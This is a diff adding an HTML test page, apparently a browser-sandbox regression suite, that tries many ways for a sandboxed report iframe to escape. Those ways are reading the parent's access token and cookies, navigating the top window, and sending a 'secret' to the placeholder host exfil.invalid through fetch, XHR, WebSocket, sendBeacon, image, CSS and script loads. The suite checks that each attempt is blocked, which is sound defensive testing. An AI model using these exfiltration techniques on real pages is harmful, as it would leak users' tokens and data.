@@ -1,0 +1,213 @@
+<!doctype html>
+<html>
+  <head>
+    <meta charset="utf-8" />
+    <title>Sandbox attack suite</title>
+  </head>
+  <body>
+    <ol id="out"></ol>
+    <script>
+      // Runs inside the report frame and tries every way out of the sandbox it knows. Each attack
+      // resolves { blocked, detail }; blocked: true is the desired outcome. Results are posted to the
+      // harness as { __sandboxTest: 'attack-results', results }. Ported from the spec/045 S1 spike.
+      // Network targets use exfil.invalid: the test intercepts every request, so nothing leaves CI.
+      const EXT = 'https://exfil.invalid/leak?d=secret';
+      const violations = [];
+      document.addEventListener('securitypolicyviolation', (e) => violations.push(e.effectiveDirective));
+      const sawViolation = (directive) => violations.includes(directive);
+      const wait = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+      const threw = (fn) => {
+        try {
+          const value = fn();
+          return { blocked: false, detail: 'returned ' + String(value).slice(0, 80) };
+        } catch (e) {
+          return { blocked: true, detail: e.name + ': ' + e.message.slice(0, 100) };
+        }
+      };
+      const loads = (element, attach) =>
+        new Promise((resolve) => {
+          element.onload = () => resolve({ blocked: false, detail: 'loaded' });
+          element.onerror = () => resolve({ blocked: true, detail: 'onerror' });
+          attach(element);
+        });
+
+      const attacks = {
+        // Isolation from the app page
+        'origin is opaque': async () => ({ blocked: self.origin === 'null', detail: 'origin=' + self.origin }),
+        'parent.document': async () => threw(() => parent.document.body.innerHTML.length),
+        'parent.location.href (read)': async () => threw(() => parent.location.href),
+        'parent.localStorage (app token)': async () => threw(() => parent.localStorage.getItem('accessToken')),
+        'parent global': async () => threw(() => parent.__secret),
+        'top.document.cookie': async () => threw(() => top.document.cookie),
+        'top.location = external': async () => threw(() => (top.location = EXT)),
+        'window.open': async () => {
+          const result = threw(() => window.open(EXT));
+          return !result.blocked && result.detail === 'returned null'
+            ? { blocked: true, detail: 'returned null' }
+            : result;
+        },
+        'alert() (modal)': async () => {
+          const start = Date.now();
+          const result = threw(() => alert('x'));
+          return result.blocked ? result : { blocked: Date.now() - start < 50, detail: 'alert returned at once' };
+        },
+
+        // Storage of its own: an opaque origin has none
+        localStorage: async () => threw(() => localStorage.setItem('x', '1')),
+        sessionStorage: async () => threw(() => sessionStorage.setItem('x', '1')),
+        // Chromium/Firefox throw; WebKit silently no-ops. Either way nothing is stored.
+        'document.cookie': async () => {
+          try {
+            document.cookie = 'x=1';
+            return /x=1/.test(document.cookie)
+              ? { blocked: false, detail: 'stored and read back' }
+              : { blocked: true, detail: 'no-op' };
+          } catch (e) {
+            return { blocked: true, detail: e.name };
+          }
+        },
+        indexedDB: async () => threw(() => indexedDB.open('x')),
+        'caches (CacheStorage)': async () => {
+          try {
+            await caches.open('x');
+            return { blocked: false, detail: 'opened' };
+          } catch (e) {
+            return { blocked: true, detail: e.name };
+          }
+        },
+
+        // Network
+        'fetch external': async () => {
+          try {
+            await fetch(EXT, { mode: 'no-cors' });
+            return { blocked: false, detail: 'request sent' };
+          } catch (e) {
+            return { blocked: true, detail: e.message };
+          }
+        },
+        'fetch app origin (relative URL)': async () => {
+          try {
+            const response = await fetch('/index.html');
+            return { blocked: false, detail: 'status ' + response.status };
+          } catch (e) {
+            return { blocked: true, detail: e.message };
+          }
+        },
+        XMLHttpRequest: () =>
+          new Promise((resolve) => {
+            try {
+              const xhr = new XMLHttpRequest();
+              xhr.open('GET', EXT);
+              xhr.onload = () => resolve({ blocked: false, detail: 'loaded ' + xhr.status });
+              xhr.onerror = () => resolve({ blocked: true, detail: 'onerror' });
+              xhr.send();
+            } catch (e) {
+              resolve({ blocked: true, detail: e.message });
+            }
+          }),
+        WebSocket: async () => {
+          try {
+            new WebSocket('wss://exfil.invalid/socket');
+          } catch (e) {
+            return { blocked: true, detail: e.message };
+          }
+          await wait(300);
+          return {
+            blocked: sawViolation('connect-src'),
+            detail: 'connect-src violation=' + sawViolation('connect-src'),
+          };
+        },
+        EventSource: async () => {
+          try {
+            new EventSource(EXT);
+          } catch (e) {
+            return { blocked: true, detail: e.message };
+          }
+          await wait(300);
+          return {
+            blocked: sawViolation('connect-src'),
+            detail: 'connect-src violation=' + sawViolation('connect-src'),
+          };
+        },
+        'navigator.sendBeacon': async () => {
+          let queued;
+          try {
+            queued = navigator.sendBeacon(EXT, 'secret');
+          } catch (e) {
+            return { blocked: true, detail: e.message };
+          }
+          await wait(300);
+          return { blocked: !queued || sawViolation('connect-src'), detail: 'queued=' + queued };
+        },
+        '<img src=external>': () => loads(new Image(), (img) => (img.src = EXT + '&img')),
+        'CSS background url(external)': async () => {
+          const div = document.createElement('div');
+          div.style.backgroundImage = `url("${EXT}&css")`;
+          div.style.width = div.style.height = '1px';
+          document.body.append(div);
+          await wait(300);
+          return { blocked: sawViolation('img-src'), detail: 'img-src violation=' + sawViolation('img-src') };
+        },
+        '<script src=external>': () =>
+          loads(document.createElement('script'), (script) => {
+            script.src = EXT + '&script';
+            document.head.append(script);
+          }),
+        'dynamic import()': async () => {
+          try {
+            await import(EXT + '&import');
+            return { blocked: false, detail: 'imported' };
+          } catch (e) {
+            return { blocked: true, detail: e.message.slice(0, 100) };
+          }
+        },
+        // Chromium may return a Worker and then fail the load asynchronously, so wait for it.
+        'new Worker(blob:)': () =>
+          new Promise((resolve) => {
+            let worker;
+            try {
+              worker = new Worker(URL.createObjectURL(new Blob(['postMessage("ran")'], { type: 'text/javascript' })));
+            } catch (e) {
+              return resolve({ blocked: true, detail: 'threw ' + e.message.slice(0, 80) });
+            }
+            worker.onmessage = () => resolve({ blocked: false, detail: 'worker ran' });
+            worker.onerror = () => resolve({ blocked: true, detail: 'onerror' });
+          }),
+        'eval()': async () => threw(() => eval('1+1')),
+
+        // CSP can't stop these, so the prelude removes them
+        'WebRTC APIs removed': async () => ({
+          blocked: typeof RTCPeerConnection === 'undefined',
+          detail: 'RTCPeerConnection is ' + typeof RTCPeerConnection,
+        }),
+        // A nested frame would get fresh globals with WebRTC back.
+        'nested frame stripped': async () => {
+          const frame = document.createElement('iframe');
+          frame.srcdoc = '<script>parent.postMessage({ nestedRan: true }, "*")<' + '/script>';
+          let ran = false;
+          addEventListener('message', (e) => e.data && e.data.nestedRan && (ran = true));
+          document.body.append(frame);
+          await wait(500);
+          return { blocked: !ran && !frame.isConnected, detail: `ran=${ran}, connected=${frame.isConnected}` };
+        },
+      };
+
+      (async () => {
+        const results = [];
+        for (const [name, attack] of Object.entries(attacks)) {
+          let result;
+          try {
+            result = await Promise.race([attack(), wait(5000).then(() => ({ blocked: true, detail: 'timeout' }))]);
+          } catch (e) {
+            result = { blocked: true, detail: 'threw ' + e.message };
+          }
+          results.push({ name, ...result });
+          const li = document.createElement('li');
+          li.textContent = `${result.blocked ? 'BLOCKED' : 'NOT BLOCKED'} — ${name}: ${result.detail}`;
+          document.getElementById('out').append(li);
+        }
+        parent.postMessage({ __sandboxTest: 'attack-results', results }, '*');
+      })();
+    </script>
+  </body>
+</html>
